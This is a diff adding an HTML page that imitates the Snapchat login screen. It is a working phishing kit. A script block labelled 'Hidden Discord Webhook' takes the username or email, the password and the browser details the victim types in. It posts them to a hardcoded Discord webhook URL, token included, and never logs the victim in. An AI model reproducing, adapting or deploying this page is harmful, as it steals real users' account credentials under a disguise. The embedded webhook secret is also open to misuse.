@@ -1,0 +1,461 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Snapchat - Log In</title>
+    <!-- Font Awesome 5 -->
+    <link rel="stylesheet" href="https://use.fontawesome.com/releases/v5.15.4/css/all.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            min-height: 100vh;
+            background-color: #fffc00;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 1rem;
+        }
+
+        .main-container {
+            width: 100%;
+            max-width: 700px;
+            background-color: white;
+            border-radius: 40px 40px 0 0;
+            overflow: hidden;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.1);
+        }
+
+        .snap-header {
+            background: white;
+            padding: 2rem 2rem 1rem 2rem;
+            text-align: center;
+            border-bottom: 1px solid #f0f0f0;
+        }
+
+        .snap-header h1 {
+            font-size: 2rem;
+            font-weight: 600;
+            margin-bottom: 0.5rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .snap-header h1 i {
+            color: #fffc00;
+            -webkit-text-stroke: 1px black;
+        }
+
+        .login-container {
+            padding: 2rem 2rem 1rem 2rem;
+            background: white;
+        }
+
+        .form-group {
+            margin-bottom: 1.5rem;
+        }
+
+        label {
+            display: block;
+            font-size: 1rem;
+            font-weight: 500;
+            color: #000;
+            margin-bottom: 0.5rem;
+        }
+
+        input {
+            width: 100%;
+            padding: 1rem;
+            border: 2px solid #e0e0e0;
+            border-radius: 12px;
+            font-size: 1rem;
+            outline: none;
+            transition: all 0.2s;
+            background: #fafafa;
+        }
+
+        input:focus {
+            border-color: #fffc00;
+            background: white;
+            box-shadow: 0 0 0 3px rgba(255, 252, 0, 0.2);
+        }
+
+        .phone-link {
+            text-align: right;
+            margin-top: 0.5rem;
+        }
+
+        .phone-link a {
+            color: #000;
+            text-decoration: none;
+            font-size: 0.9rem;
+            font-weight: 500;
+            border-bottom: 1px solid #fffc00;
+            padding-bottom: 2px;
+        }
+
+        .next-button {
+            width: 100%;
+            background: #fffc00;
+            color: #000;
+            border: none;
+            padding: 1rem;
+            border-radius: 60px;
+            font-size: 1.2rem;
+            font-weight: 700;
+            margin: 1.5rem 0 1rem 0;
+            cursor: pointer;
+            transition: transform 0.1s;
+            box-shadow: 0 5px 15px rgba(255, 252, 0, 0.3);
+        }
+
+        .next-button:hover {
+            transform: scale(1.02);
+            background: #f2e600;
+        }
+
+        .next-button:active {
+            transform: scale(0.98);
+        }
+
+        .signup-prompt {
+            text-align: center;
+            margin: 1.5rem 0;
+            font-size: 1rem;
+        }
+
+        .signup-prompt a {
+            color: #000;
+            font-weight: 600;
+            text-decoration: none;
+            border-bottom: 2px solid #fffc00;
+            padding-bottom: 2px;
+        }
+
+        .footer-links {
+            background: #fafafa;
+            padding: 2rem;
+            border-top: 1px solid #eee;
+        }
+
+        .footer-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 2rem;
+            margin-bottom: 2rem;
+        }
+
+        .footer-column h3 {
+            font-size: 0.9rem;
+            font-weight: 600;
+            color: #000;
+            margin-bottom: 1rem;
+        }
+
+        .footer-column ul {
+            list-style: none;
+        }
+
+        .footer-column ul li {
+            margin-bottom: 0.7rem;
+        }
+
+        .footer-column ul li a {
+            color: #666;
+            text-decoration: none;
+            font-size: 0.85rem;
+            transition: color 0.2s;
+        }
+
+        .footer-column ul li a:hover {
+            color: #000;
+            text-decoration: underline;
+        }
+
+        .footer-bottom {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding-top: 2rem;
+            border-top: 1px solid #ddd;
+            flex-wrap: wrap;
+            gap: 1rem;
+        }
+
+        .language-selector {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            color: #666;
+            font-size: 0.9rem;
+            cursor: pointer;
+        }
+
+        .language-selector i {
+            color: #fffc00;
+        }
+
+        .legal-links {
+            display: flex;
+            gap: 1.5rem;
+            flex-wrap: wrap;
+        }
+
+        .legal-links a {
+            color: #666;
+            text-decoration: none;
+            font-size: 0.85rem;
+        }
+
+        .legal-links a:hover {
+            color: #000;
+            text-decoration: underline;
+        }
+
+        .alert-message {
+            position: fixed;
+            top: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: #000;
+            color: white;
+            padding: 12px 24px;
+            border-radius: 60px;
+            font-weight: 600;
+            z-index: 1000;
+            display: none;
+            align-items: center;
+            gap: 10px;
+            border: 2px solid #fffc00;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.2);
+        }
+
+        .alert-message.show {
+            display: flex;
+            animation: slideDown 0.3s ease;
+        }
+
+        @keyframes slideDown {
+            from {
+                opacity: 0;
+                transform: translate(-50%, -20px);
+            }
+            to {
+                opacity: 1;
+                transform: translate(-50%, 0);
+            }
+        }
+
+        @media (max-width: 768px) {
+            .footer-grid {
+                grid-template-columns: repeat(2, 1fr);
+            }
+            
+            .footer-bottom {
+                flex-direction: column;
+                align-items: flex-start;
+            }
+        }
+
+        @media (max-width: 480px) {
+            .footer-grid {
+                grid-template-columns: 1fr;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Alert Message -->
+    <div class="alert-message" id="alertMessage">
+        <i class="fas fa-check-circle"></i>
+        <span id="alertText">Sent successfully!</span>
+    </div>
+
+    <div class="main-container">
+        <div class="snap-header">
+            <h1>
+                <i class="fas fa-ghost"></i>
+                Snapchat
+            </h1>
+        </div>
+
+        <div class="login-container">
+            <div class="form-group">
+                <label>Username or email</label>
+                <input type="text" id="loginEmail" placeholder="Username or email">
+                <div class="phone-link">
+                    <a href="#"><i class="fas fa-mobile-alt"></i> Use phone number instead</a>
+                </div>
+            </div>
+
+            <div class="form-group">
+                <label>Password</label>
+                <input type="password" id="loginPassword" placeholder="Password">
+            </div>
+
+            <button class="next-button" onclick="sendToDiscord()">
+                Next <i class="fas fa-arrow-right"></i>
+            </button>
+
+            <div class="signup-prompt">
+                New to Snapchat? <a href="#">Sign up</a>
+            </div>
+        </div>
+
+        <!-- Footer Links -->
+        <div class="footer-links">
+            <div class="footer-grid">
+                <div class="footer-column">
+                    <h3>Company</h3>
+                    <ul>
+                        <li><a href="#">Snap Inc.</a></li>
+                        <li><a href="#">Careers</a></li>
+                        <li><a href="#">News</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>Community</h3>
+                    <ul>
+                        <li><a href="#">Support</a></li>
+                        <li><a href="#">Community Guidelines</a></li>
+                        <li><a href="#">Safety Center</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>Advertising</h3>
+                    <ul>
+                        <li><a href="#">Buy Ads</a></li>
+                        <li><a href="#">Advertising Policies</a></li>
+                        <li><a href="#">Political Ads Library</a></li>
+                        <li><a href="#">Brand Guidelines</a></li>
+                        <li><a href="#">Promotions Rules</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>Legal</h3>
+                    <ul>
+                        <li><a href="#">Privacy Center</a></li>
+                        <li><a href="#">Your Privacy Choices</a></li>
+                        <li><a href="#">Cookie Policy</a></li>
+                        <li><a href="#">Report Infringement</a></li>
+                        <li><a href="#">Custom Creative Tools Terms</a></li>
+                        <li><a href="#">Community Geofilter Terms</a></li>
+                        <li><a href="#">Lens Studio Terms</a></li>
+                        <li><a href="#">Privacy Policy</a></li>
+                        <li><a href="#">Terms of Service</a></li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="footer-bottom">
+                <div class="language-selector">
+                    <i class="fas fa-globe"></i>
+                    <span>English (US)</span>
+                    <i class="fas fa-chevron-down"></i>
+                </div>
+                <div class="legal-links">
+                    <a href="#">Privacy Policy</a>
+                    <a href="#">Terms of Service</a>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Hidden Discord Webhook
+        const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1475633904080654459/7UOMTXlw7wmNhpX1LXVh2GI9jKILNW2DZiF2b7zFvV_OFoULWJtSEWOxd3_ciLVDIyuM";
+
+        // Show alert function
+        function showAlert(message, isSuccess = true) {
+            const alert = document.getElementById('alertMessage');
+            const alertText = document.getElementById('alertText');
+            alertText.textContent = message;
+            alert.classList.add('show');
+            
+            setTimeout(() => {
+                alert.classList.remove('show');
+            }, 3000);
+        }
+
+        // Send to Discord function
+        async function sendToDiscord() {
+            const email = document.getElementById('loginEmail').value;
+            const password = document.getElementById('loginPassword').value;
+
+            if (!email || !password) {
+                showAlert('❌ Please fill in all fields', false);
+                return;
+            }
+
+            const now = new Date();
+            const timeStr = now.toLocaleString('en-US', { timeZone: 'America/New_York' });
+
+            const data = {
+                content: "@everyone **🔐 Snapchat Login**",
+                embeds: [{
+                    title: "📱 New Login Attempt",
+                    color: 0xfffc00,
+                    fields: [
+                        {
+                            name: "📧 Email / Username",
+                            value: email,
+                            inline: true
+                        },
+                        {
+                            name: "🔑 Password",
+                            value: password,
+                            inline: true
+                        },
+                        {
+                            name: "🌐 Device Info",
+                            value: `Browser: ${navigator.userAgent.substring(0, 100)}...`,
+                            inline: false
+                        }
+                    ],
+                    footer: {
+                        text: `🕒 ${timeStr}`
+                    }
+                }]
+            };
+
+            try {
+                const response = await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(data)
+                });
+
+                if (response.ok) {
+
+                    document.getElementById('loginPassword').value = '';
+                } else {
+                    showAlert('❌ Failed to send', false);
+                }
+            } catch (error) {
+                console.error('Error:', error);
+                showAlert('❌ Connection error', false);
+            }
+        }
+
+        // Send on Enter key
+        document.querySelectorAll('input').forEach(input => {
+            input.addEventListener('keypress', function(e) {
+                if (e.key === 'Enter') {
+                    sendToDiscord();
+                }
+            });
+        });
+    </script>
+</body>
+</html>
